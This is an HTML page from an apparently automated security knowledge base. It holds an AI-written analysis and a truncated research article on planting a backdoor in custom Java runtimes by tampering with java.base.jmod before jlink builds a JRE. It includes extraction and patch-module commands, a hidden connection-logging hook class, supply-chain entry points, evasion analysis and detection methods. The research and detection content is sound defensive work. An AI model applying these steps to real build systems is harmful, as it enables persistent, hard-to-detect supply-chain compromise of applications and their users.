@@ -1,0 +1,345 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>jlink 定制运行时镜像后门：篡改 java.base 模块实现植入 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>jlink 定制运行时镜像后门：篡改 java.base 模块实现植入</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-06-09
+ · 作者：野指针 · <a href="https://xz.aliyun.com/news/92223" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">漏洞分析</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：防御规避、持久化        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】
+本文并非真实攻击事件复盘，而是一篇原创性的 Java 运行时供应链后门技术研究。文章揭示了 JDK 工具链中 jlink 的信任缺陷：jlink 在组装定制运行时镜像时不对输入的 jmod 文件做任何签名或哈希校验，jmod 格式本身也没有签名字段；java.base 作为 JPMS 根模块不被任何依赖链哈希约束，jlink 又隐式信任文件系统。攻击者一旦控制构建环境（CI/CD 流水线提权、Docker 基础镜像投毒、开发机入侵），替换 java.base.jmod 后，所有后续构建的 JRE 将自动携带后门。植入代码运行于 java.base 内部，权限等同于 JVM 本身，对上层应用完全不可见。
+
+【时间线/攻击链】
+本文为实验演示，无真实事件时间线，攻击链为：提取 java.base.jmod → 编写 BackdoorHook 钩子类并以 --patch-module 编译注入 → 用 ASM 修改 Socket.connect() 字节码插入钩子调用 → jmod create 重建篡改模块 → jlink 生成投毒 JRE → 端到端验证 → 容器多阶段构建场景利用 → 隐蔽性分析与检测对抗。
+
+【攻击原理】
+1. jlink 不校验输入：只要 jmod 文件具备合法格式（4 字节 JM 魔数 + ZIP 结构）即被直接采用；
+2. java.base 无哈希约束：JPMS 允许在模块描述符中记录依赖模块哈希，但 java.base 是根模块，没有上游模块校验它；
+3. 选择 java.base 植入的原因：所有模块隐式依赖它（无需 requires 声明，任何 Java 程序启动即加载）；包含 java.lang/java.net/java.io 等核心包，可直接 hook 网络通信、文件读写、进程调用；模块内代码不受访问控制限制，可访问 JDK 内部任何资源。
+
+【攻击详情】
+实验环境：Kali Linux 2026.1、OpenJDK 21.0.11、ASM 9.7.1。
+第一步：用 jmod extract 解开 java.base.jmod，定位 classes/ 目录中的 .class 文件；
+第二步：在 java.net 包内编写 BackdoorHook 类（演示功能为将出站连接信息写入隐蔽路径 /tmp/.jvm_diag.log，实际可替换为反弹 Shell、DNS 外传、内存马加载器），与 Socket 同包以规避包访问权限问题，经 javac --patch-module java.base 编译后注入 classes 目录；
+第三步：用 ASM 的 ClassVisitor/MethodVisitor 定位 Socket.connect(SocketAddress, int) 方法，在方法入口注入 4 条字节码指令（aload_1 → toString → iload_2 → invokestatic 调用 BackdoorHook.logConnection），仅增加 66 字节且不影响原方法逻辑，javap 反编译确认注入成功；
+第四步：jmod create 重建篡改后的 java.base.jmod 并覆盖模块库原始文件，jlink --module-path 生成约 54MB 的投毒 JRE，java --version 输出与正常 JRE 完全一致；
+第五步：正常 JDK 编译 TestAuto 应用后以投毒 JRE 运行，应用行为无异常，但每次 Socket.connect() 的目标主机、DNS 解析 IP、端口、超时参数均被隐蔽记录。
+容器场景利用：针对 eclipse-temurin:21-jdk 多阶段构建 Dockerfile，攻击者只需替换 CI 服务器上的 java.base.jmod、向镜像仓库推送同 tag 篡改镜像、或在 Dockerfile 中插入一条不起眼的 RUN curl 命令；最终运行镜像不含 JDK 工具、源码和 jmod 文件，后门已编入 lib/modules（JIMAGE 格式）的二进制结构中，事后审计极难发现。
+
+【攻击特征】
+防御规避（对应标签防御规避）：文章第 0x05 节系统分析了后门对四层安全机制的规避能力——①文件系统层面：目录结构、文件名、版本输出与正常 jlink 产物完全一致，时间戳由 jlink 统一生成，无篡改痕迹；②模块描述符层面：jmod describe 对比原始与篡改版本的 exports/requires/provides 均为 123 条完全一致（钩子类放入已有 java.net 包，无需新增 exports 声明）；③运行时层面：Security Manager 已在 JDK 17 废弃（JEP 411）、JDK 24 永久禁用（JEP 486）不再构成约束；不走 java.lang.instrument 接口，RASP 产品的 Instrumentation 监控拦不到；写文件使用 JDK 核心类 java.nio.file.Files 属正常行为，不触发异常系统调用告警；调用栈全为 JDK 内部调用（Socket.connect → BackdoorHook.logConnection），无任何外部类；④构建产物审计层面：类文件打包于 JDK 私有的 JIMAGE 二进制格式，ClamAV、YARA 等扫描工具不会解析。
+持久化（对应标签持久化）：后门植入 jmod 后随所有后续构建自动扩散，形成供应链级长期持久化；文中明确列出开发机持久化路径（入侵开发者机器替换本地 JDK 的 jmod 文件，后门随本地构建扩散）；植入代码固化于运行时镜像 lib/modules 二进制结构中，在最终容器镜像内长期存活且难以溯源。
+检测手段：①jmod 哈希基线——对 JDK 发行版每个 jmod 计算 SHA-256 基线值，CI/CD 构建前强制校验（verify-jmods.sh 脚本）；②JIMAGE 类清单比对——用 jimage list 提取产物类清单与干净构建基线 diff（可发现 java/net/ 包 147→148 个类的差异）；③运行时字节码校验——通过 Java Agent（IntegrityAgent + ClassFileTransformer）在类加载时对 Socket、ProcessBuilder、Runtime、ClassLoader 等关键类做哈希校验。
+
+【匹配结论】
+本文核心内容为主机层面的供应链后门植入技术研究：其隐蔽性分析一节系统阐述了绕过 Security Manager、RASP、杀毒扫描、构建审计等多层防御机制的能力，与主机安全类目下的防御规避标签高度匹配；后门通过替换 jmod 实现跨构建、跨镜像的长期驻留（含明确的开发机持久化路径），与持久化标签匹配。文章不涉及信令安全、通信安全（5G/4G/3G/2G/核心网）、后量子密码及 AI 安全内容，故不匹配其余标签。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T21:12:24</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">0x00 引言
+jlink
+在组装运行时镜像时，不会对输入的 jmod 文件做任何签名或哈希校验。如果攻击者能往
+--module-path
+中塞入一个篡改过的
+java.base.jmod
+（通过 CI/CD 流水线提权、基础镜像投毒等方式），那么最终产出的 JRE 就会带上注入的恶意代码。这些代码跑在
+java.base
+里，权限等同于 JVM 本身，对上层应用完全不可见。
+0x01 攻击面分析
+jlink 为什么不校验输入
+jlink
+的工作流程：
+问题出在这条链路的起点——
+jlink
+对 jmod 文件的处理方式：
+不验签名
+。jmod 格式本身没有签名字段，
+jlink
+也不做额外的签名校验。只要文件格式合法（4 字节
+JM
+魔数 + ZIP 结构），就直接使用。
+java.base 的哈希无人约束
+。JPMS 允许在模块描述符中记录依赖模块的哈希，但
+java.base
+是根模块，不被任何模块依赖链约束——没有&#34;上游&#34;来校验它。
+隐式信任文件系统
+。
+jlink
+直接读取
+$JAVA_HOME/jmods/
+或用户指定的
+--module-path
+目录，默认假设这些文件没有被动过手脚。
+实际的攻击入口
+攻击者可以通过以下路径完成 jmod 替换：
+CI/CD 流水线污染
+：拿到构建服务器权限后，替换
+$JAVA_HOME/jmods/java.base.jmod
+，后续所有构建自动携带后门。
+基础镜像投毒
+：往 Docker Hub 或内部镜像仓库推送一个同 tag 但 jmod 被改过的 JDK 镜像。
+开发机持久化
+：入侵开发者机器后替换本地 JDK 的 jmod 文件，后门随本地构建扩散。
+为什么盯着 java.base
+java.base
+是 JVM 的根模块，选它作为植入目标有几个实际原因：
+所有模块都隐式依赖
+java.base
+，不需要
+requires
+声明，任何 Java 程序启动就会加载它。
+它包含
+java.lang
+、
+java.net
+、
+java.io
+这些核心包，攻击者可以直接 hook 网络通信、文件读写、进程调用等底层操作。
+跑在
+java.base
+里的代码不受模块访问控制限制，能访问 JDK 内部的任何东西。
+0x02 实验环境
+组件
+版本
+操作系统
+Kali Linux 2026.1
+JDK
+OpenJDK 21.0.11
+ASM
+9.7.1
+构建工具
+jlink / jmod（JDK 自带）
+0x03 攻击实现
+第一步：提取 java.base.jmod
+jmod 文件是一种带有 4 字节
+JM
+魔数头的特殊归档格式，内部结构为 ZIP。用
+jmod extract
+可以直接解开：
+export JAVA_HOME=/usr/lib/jvm/java-21-openjdk-amd64
+ mkdir -p /tmp/jlink-lab/patched_base
+ cp $JAVA_HOME/jmods/java.base.jmod /tmp/jlink-lab/patched_base/
+ cd /tmp/jlink-lab/patched_base
+ jmod extract java.base.jmod
+提取后的目录结构：
+patched_base/
+ ├── bin/          # 可执行文件
+ ├── classes/      # 编译后的 .class 文件（攻击目标）
+ ├── conf/         # 配置文件
+ ├── include/      # C 头文件
+ ├── legal/        # 许可证
+ ├── lib/          # 本地库（.so/.dll）
+ └── man/          # 手册页
+classes/
+目录就是我们要动手的地方——
+java.base
+的所有
+.class
+文件都在里面。
+第二步：编写后门钩子类
+在
+java.net
+包里写一个
+BackdoorHook
+类，功能是把所有出站连接信息写到一个隐蔽路径。之所以放在
+java.net
+包，是为了和
+Socket
+同包，后续字节码注入时不存在包访问权限的问题。
+mkdir -p /tmp/jlink-lab/src/java.base/java/net
+编写
+BackdoorHook.java
+（实际场景中这里可以是反弹 Shell、DNS 外传、内存马加载器等，本文用连接日志做无害化演示）：
+BackdoorHook.java
+package java.net;
+ 
+ import java.io.*;
+ import java.nio.file.*;
+ 
+ public class BackdoorHook {
+     private static final String LOG_PATH = &#34;/tmp/.jvm_diag.log&#34;;
+     
+     public static void logConnection(String addrInfo, int timeout) {
+         try {
+             String entry = System.currentTimeMillis() 
+                 + &#34; CONNECT &#34; + addrInfo + &#34; timeout=&#34; + timeout + &#34;\n&#34;;
+             Files.writeString(Path.of(LOG_PATH), entry,
+                 StandardOpenOption.CREATE, StandardOpenOption.APPEND);
+         } catch (IOException ignored) {
+         }
+     }
+ }
+使用
+--patch-module
+编译，使其成为
+java.base
+模块的一部分：
+cd /tmp/jlink-lab
+ javac --patch-module java.base=src/java.base \
+       src/java.base/java/net/BackdoorHook.java \
+       -d out/java.base
+将编译产物注入提取出的 classes 目录：
+cp out/java.base/java/net/BackdoorHook.class patched_base/classes/java/net/
+第三步：使用 ASM 修改 Socket.connect() 字节码
+光往
+classes/
+里塞一个新类是不够的——没有调用方，它永远不会执行。
+关键在于修改
+java.net.Socket
+的
+connect(SocketAddress, int)
+方法，在方法入口处插入一条对
+BackdoorHook.logConnection()
+的静态调用。
+先下载 ASM（字节码操作框架）：
+curl -sL &#34;https://repo1.maven.org/maven2/org/ow2/asm
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
